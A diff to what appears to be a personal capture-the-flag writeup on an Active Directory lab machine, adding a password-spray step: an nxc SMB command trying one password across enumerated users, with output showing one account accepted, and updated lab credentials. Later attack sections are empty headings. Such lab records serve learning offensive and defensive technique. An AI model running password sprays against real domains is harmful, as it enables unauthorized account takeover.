@@ -9,8 +9,8 @@ Disclaimer: This writeup is for my personal learning record only. Please kindly 
 
 DOMAIN=WELCOME.local
 IP=10.0.30.53
-USER=e.hills
-PASS='Il0vemyj0b2025!'
+USER=a.harris
+PASS='Welcome2025!@'
 
 ## Enumeration 
 
@@ -58,6 +58,33 @@ SMB         10.0.30.53      445    DC01             svc_ca                      
 SMB         10.0.30.53      445    DC01             svc_web                       2025-09-13 21:40:40 0       Web Server in Progress 
 SMB         10.0.30.53      445    DC01             [*] Enumerated 11 local users: WELCOME
 ```
+
+#### spray
+```
+nxc smb $IP -u users.txt -p 'Welcome2025!@' --continue-on-success 
+SMB         10.0.30.53      445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:WELCOME.local) (signing:True) (SMBv1:None) (Null Auth:True)                                                                                                                                             
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\e.hills:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\j.crickets:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\e.blanch:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\i.park:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\j.johnson:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [+] WELCOME.local\a.harris:Welcome2025!@ 
+SMB         10.0.30.53      445    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\svc_ca:Welcome2025!@ STATUS_LOGON_FAILURE 
+SMB         10.0.30.53      445    DC01             [-] WELCOME.local\svc_web:Welcome2025!@ STATUS_LOGON_FAILURE 
+
+
+```
+
+DOMAIN=WELCOME.local
+IP=10.0.30.53
+USER=a.harris
+PASS='Welcome2025!@'
+
+### Pivot 
+
+![](assets/Pasted%20image%2020261228204402.png)
+
 ## Initial Access 
 ## Privilege Escalation 
 ## Post Exploitation 
